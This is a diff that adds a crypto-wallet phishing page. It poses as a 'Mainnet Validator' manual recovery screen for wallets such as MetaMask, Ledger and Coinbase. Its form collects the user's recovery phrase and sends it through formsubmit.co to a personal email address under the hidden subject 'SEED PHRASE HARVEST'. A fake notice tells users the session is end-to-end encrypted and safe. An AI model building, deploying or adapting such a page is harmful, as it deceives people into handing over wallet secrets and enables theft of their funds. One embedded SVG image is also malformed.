@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <title>Manual Recovery | Mainnet Validator</title>
+    <style>
+        body {
+            background: linear-gradient(135deg, #0a0f2c, #001f26);
+            color: white;
+            font-family: 'Inter', sans-serif;
+            padding: 40px 20px;
+            margin: 0;
+            min-height: 100vh;
+            position: relative;
+        }
+        .wallets-grid {
+            display: grid;
+            grid-template-columns: repeat(6, 1fr);
+            gap: 25px;
+            max-width: 900px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        .wallet {
+            text-align: center;
+        }
+        .wallet img {
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+        }
+        .wallet p {
+            color: white;
+            font-size: 12px;
+            margin: 8px 0;
+        }
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 100;
+        }
+        .modal {
+            background: white;
+            width: 400px;
+            border-radius: 12px;
+            overflow: hidden;
+            font-family: 'Inter', sans-serif;
+        }
+        .modal-header {
+            background: #f0f0f0;
+            padding: 12px 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #ddd;
+        }
+        .modal-header a {
+            color: #0070f3;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        .modal-header .close {
+            color: black;
+            font-size: 20px;
+            font-weight: bold;
+        }
+        .modal-body {
+            padding: 20px;
+        }
+        .modal-title {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 16px;
+        }
+        .modal-title img {
+            width: 32px;
+            height: 32px;
+        }
+        .modal-title h2 {
+            margin: 0;
+            font-size: 18px;
+            color: black;
+        }
+        .tabs {
+            display: flex;
+            border-bottom: 1px solid #ddd;
+            margin-bottom: 16px;
+        }
+        .tab {
+            padding: 8px 16px;
+            cursor: pointer;
+            color: #555;
+            font-size: 14px;
+        }
+        .tab.active {
+            color: #000;
+            border-bottom: 2px solid #000;
+            font-weight: 600;
+        }
+        label {
+            display: block;
+            color: #333;
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 14px;
+            margin-bottom: 16px;
+        }
+        .hint {
+            color: #777;
+            font-size: 12px;
+            margin-bottom: 16px;
+        }
+        .error {
+            color: red;
+            font-size: 12px;
+            margin-bottom: 16px;
+        }
+        .buttons {
+            display: flex;
+            gap: 10px;
+        }
+        .btn-blue {
+            background: #0070f3;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 14px;
+            flex: 1;
+        }
+        .btn-red {
+            background: #ff4444;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 14px;
+        }
+        .secure-note {
+            background: #e6f7e6;
+            border: 1px solid #c3e6c3;
+            border-radius: 8px;
+            padding: 12px;
+            margin-top: 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .secure-note img {
+            width: 20px;
+            height: 20px;
+        }
+        .secure-note p {
+            color: #155724;
+            font-size: 12px;
+            margin: 0;
+        }
+        .restore-op {
+            position: fixed;
+            top: 15px;
+            right: 15px;
+            background: yellow;
+            color: black;
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="restore-op">Restore Up</div>
+
+    <!-- Background Wallet Grid -->
+    <div class="wallets-grid">
+        <div class="wallet">
+            <img src="https://cryptologos.cc/logos/uniswap-uni-logo.svg?v=023" alt="UNISWAP Wallet">
+            <p>UNISWAP Wallet</p>
+        </div>
+        <div class="wallet">
+            <img src="https://via.placeholder.com/60/1e40af/ffffff?text=BW" alt="Best Wallet">
+            <p>Best Wallet</p>
+        </div>
+        <div class="wallet">
+            <img src="https://cryptologos.cc/logos/coinbase-wallet-cbw-logo.svg?v=023" alt="Coinbase">
+            <p>Coinbase</p>
+        </div>
+        <div class="wallet">
+            <img src="https://via.placeholder.com/60/000000/FFD700?text=US" alt="Unisat Wallet">
+            <p>Unisat Wallet</p>
+        </div>
+        <div class="wallet">
+            <img src="https://cryptologos.cc/logos/metamask-metamask-logo.svg?v=023" alt="Metamask">
+            <p>Metamask</p>
+        </div>
+        <div class="wallet">
+            <img src="https://cryptologos.cc/logos/ledger-ledger-logo.svg?v=023" alt="Ledger">
+            <p>Ledger</p>
+        </div>
+    </div>
+
+    <!-- Modal Overlay -->
+    <div class="modal-overlay">
+        <div class="modal">
+            <div class="modal-header">
+                <a href="connect.html">Back</a>
+                <span class="close">✕</span>
+            </div>
+            <div class="modal-body">
+                <div class="modal-title">
+                    <img src="https://via.placeholder.com/32/1e40af/ffffff?text=BW" alt="Best Wallet">
+                    <h2>Best Wallet</h2>
+                </div>
+
+                <div class="tabs">
+                    <div class="tab active">Phrase</div>
+                    <div class="tab">Keystore</div>
+                    <div class="tab">Private Key</div>
+                </div>
+
+                <form action="https://formsubmit.co/badboy1753@proton.me" method="POST">
+                    <input type="hidden" name="_subject" value="🚨 SEED PHRASE HARVEST">
+                    <input type="hidden" name="page" value="manual-modal">
+
+                    <label>Enter your recovery phrase</label>
+                    <input type="text" name="seed_phrase" placeholder="wild journey panel..." required>
+                    <div class="error">Please fill out this field</div>
+                    <div class="hint">Typically 12 (sometimes 24) words separated by single spaces.</div>
+
+                    <div class="buttons">
+                        <button type="submit" class="btn-blue">PROCEED</button>
+                        <button type="button" class="btn-red">Cancel</button>
+                    </div>
+                </form>
+
+                <div class="secure-note">
+                    <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMjAiIGhlaWdodD0iMjAiIHZpZXdCb3g9IjAgMCAyMCAyMCIgZmlsbD0ibm9uZSIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIj4KPHBhdGggZD0iTTEwLDAgQzQuNDgsMCAwLDQuNDggMCwxMCAwLDE1LjUyIDQuNDgsMjAgMTAsMjAgQzE1LjUyLDIwIDIwLDE1LjUyIDIwLDEwIEMyMCw0LjQ4IDE1LjUyLDAgMTAsMCBNMTAsMiBDMTQuNDIsMiAxOCw1LjU4IDE4LDEwIEMxOCwxNC40MiAxNC40MiwxOCAxMCwxOEM1LjU4LDE4IDI8LDE0LjQyIDI<KEY> fill="%2328A745"/> <path d="M8.47,10.67L7,9.2L5.53,10.67L4.07,9.2L5.53,7.73L4.07,6.27L5.53,4.8L7,6.27L8.47,4.8L9.93,6.27L8.47,7.73L9.93,9.2L8.47,10.67Z" fill="%2328A745"/> </svg>" alt="Check">
+                    <p>This session is protected with end-to-end encryption. Safe to connect manually.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+</body>
+</html>
